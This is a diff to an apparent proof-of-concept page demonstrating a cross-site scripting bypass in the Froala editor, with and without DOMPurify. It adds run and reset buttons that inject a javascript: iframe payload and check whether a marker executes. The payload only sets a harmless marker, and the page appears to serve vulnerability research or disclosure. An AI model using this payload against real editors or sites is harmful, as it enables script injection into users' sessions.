@@ -27,6 +27,11 @@
     .modes { display: flex; flex-wrap: wrap; gap: 10px; margin-bottom: 14px; }
     .modes a { padding: 6px 10px; border: 1px solid #5b4650; text-decoration: none; }
     .modes a[aria-current="true"] { border-color: #d2738a; color: #f08ca3; }
+    .test-actions { display: flex; flex-wrap: wrap; align-items: center; gap: 10px; margin: 14px 0 0; }
+    .test-actions button { padding: 7px 11px; border: 1px solid #5b4650; background: #1a1418; color: #f8e9ee; font: inherit; font-size: 0.86rem; cursor: pointer; }
+    .test-actions button:hover:not(:disabled) { border-color: #f08ca3; background: #26151c; }
+    .test-actions button:disabled { cursor: wait; opacity: 0.55; }
+    #run-status { color: #8c7c66; font-size: 0.84rem; }
     label { display: block; margin-bottom: 8px; }
     #editor { min-height: 140px; margin: 14px 0; background: #fff; color: #172033; }
     table { width: 100%; margin: 18px 0; border-collapse: collapse; font-size: 0.9rem; }
@@ -76,6 +81,12 @@
     <div class="modes">
       <a id="mode-on" href="?dp=on">DOMPurify ON</a>
       <a id="mode-off" href="?dp=off">DOMPurify OFF</a>
+    </div>
+
+    <div class="test-actions">
+      <button id="run-test" type="button" disabled>Run proof</button>
+      <button id="reset-test" type="button" disabled>Reset</button>
+      <span id="run-status" role="status">Loading editor…</span>
     </div>
 
     <p class="license-note">
@@ -129,6 +140,11 @@
   const payload = '<iframe src="javascript://%0aparent.__poc=1"></iframe>';
   const cdn = 'https://cdn.jsdelivr.net/npm';
   const text = (id, value) => { document.getElementById(id).textContent = String(value); };
+  const runButton = document.getElementById('run-test');
+  const resetButton = document.getElementById('reset-test');
+  const runStatus = document.getElementById('run-status');
+  let editor = null;
+  let running = false;
 
   document.getElementById('mode-on').setAttribute('aria-current', String(useDp));
   document.getElementById('mode-off').setAttribute('aria-current', String(!useDp));
@@ -145,12 +161,88 @@
     });
   }
 
+  function setBusy(busy) {
+    runButton.disabled = busy;
+    resetButton.disabled = busy;
+  }
+
+  function showResult() {
+    const frame = [...document.querySelectorAll('#editor iframe')]
+      .find((element) => (element.getAttribute('src') || '').includes('javascript'));
+    const result = {
+      dompurify: typeof window.DOMPurify,
+      dompurifyVersion: window.DOMPurify?.version ?? null,
+      marker: window.__poc ?? null,
+      iframeSrc: frame?.getAttribute('src') ?? null,
+      htmlGet: editor.html.get()
+    };
+    window.__pocResult = result;
+    text('dp-type', result.dompurify);
+    text('dp-version', result.dompurifyVersion ?? 'not loaded');
+    const marker = document.getElementById('marker');
+    marker.textContent = String(result.marker) + (result.marker === 1 ? ' — executed' : ' — not executed');
+    marker.className = result.marker === 1 ? 'hit' : 'miss';
+    text('iframe-src', result.iframeSrc ?? 'no javascript: iframe');
+    text('html-get', result.htmlGet);
+    document.getElementById('result').textContent = result.marker === 1
+      ? 'Proof confirmed: the marker executed in the embedding page origin.'
+      : 'Marker did not execute in this browser.';
+    console.log('[Froala PoC]', result);
+  }
+
+  function runProof() {
+    if (!editor || running) return;
+    running = true;
+    setBusy(true);
+    runStatus.textContent = 'Injecting payload…';
+    window.__poc = undefined;
+    window.__pocResult = null;
+
+    text('dp-type', typeof window.DOMPurify);
+    text('dp-version', window.DOMPurify?.version ?? 'not loaded');
+    text('marker', 'running…');
+    text('iframe-src', 'running…');
+    text('html-get', 'running…');
+    document.getElementById('marker').className = '';
+    document.getElementById('result').textContent = 'Running…';
+
+    editor.html.set('');
+    editor.html.set(payload);
+    setTimeout(() => {
+      try {
+        showResult();
+        runStatus.textContent = 'Run complete.';
+      } finally {
+        running = false;
+        setBusy(false);
+      }
+    }, 700);
+  }
+
+  function resetProof() {
+    if (!editor || running) return;
+    editor.html.set('');
+    delete window.__poc;
+    window.__pocResult = null;
+    text('dp-type', typeof window.DOMPurify);
+    text('dp-version', window.DOMPurify?.version ?? 'not loaded');
+    text('marker', 'not run');
+    text('iframe-src', 'not run');
+    text('html-get', 'editor cleared');
+    document.getElementById('marker').className = '';
+    document.getElementById('result').textContent = 'Reset. Click "Run proof" to execute the payload again.';
+    runStatus.textContent = 'Idle.';
+  }
+
   const css = document.createElement('link');
   css.rel = 'stylesheet';
   css.href = cdn + '/froala-editor@5.6.0/css/froala_editor.pkgd.min.css';
   css.integrity = 'sha384-HoUbgr3jPQiVuU+aSXYG/SC9T6xG7hwh1AVVDW0Orup0z2eEWEr2UcyPZ2jepFGJ';
   css.crossOrigin = 'anonymous';
   document.head.appendChild(css);
+
+  runButton.addEventListener('click', runProof);
+  resetButton.addEventListener('click', resetProof);
 
   try {
     if (useDp) {
@@ -170,37 +262,19 @@
       heightMin: 120,
       events: {
         initialized() {
-          this.html.set(payload);
-          setTimeout(() => {
-            const frame = [...document.querySelectorAll('iframe')]
-              .find((element) => (element.getAttribute('src') || '').includes('javascript'));
-            const result = {
-              dompurify: typeof window.DOMPurify,
-              dompurifyVersion: window.DOMPurify?.version ?? null,
-              marker: window.__poc ?? null,
-              iframeSrc: frame?.getAttribute('src') ?? null,
-              htmlGet: this.html.get()
-            };
-            window.__pocResult = result;
-            text('dp-type', result.dompurify);
-            text('dp-version', result.dompurifyVersion ?? 'not loaded');
-            const marker = document.getElementById('marker');
-            marker.textContent = String(result.marker) + (result.marker === 1 ? ' — executed' : ' — not executed');
-            marker.className = result.marker === 1 ? 'hit' : 'miss';
-            text('iframe-src', result.iframeSrc ?? 'no javascript: iframe');
-            text('html-get', result.htmlGet);
-            document.getElementById('result').textContent = result.marker === 1
-              ? 'Proof confirmed: the marker executed in the embedding page origin.'
-              : 'Marker did not execute in this browser.';
-            console.log('[Froala PoC]', result);
-          }, 700);
+          editor = this;
+          window.editor = this;
+          setBusy(false);
+          runProof();
         }
       }
     };
     if (useDp) options.DOMPurify = window.DOMPurify;
-    window.editor = new FroalaEditor('#editor', options);
+    new FroalaEditor('#editor', options);
   } catch (error) {
     document.getElementById('result').textContent = error.message;
+    runStatus.textContent = 'Editor failed to load.';
+    setBusy(false);
     console.error('[Froala PoC]', error);
   }
 })();
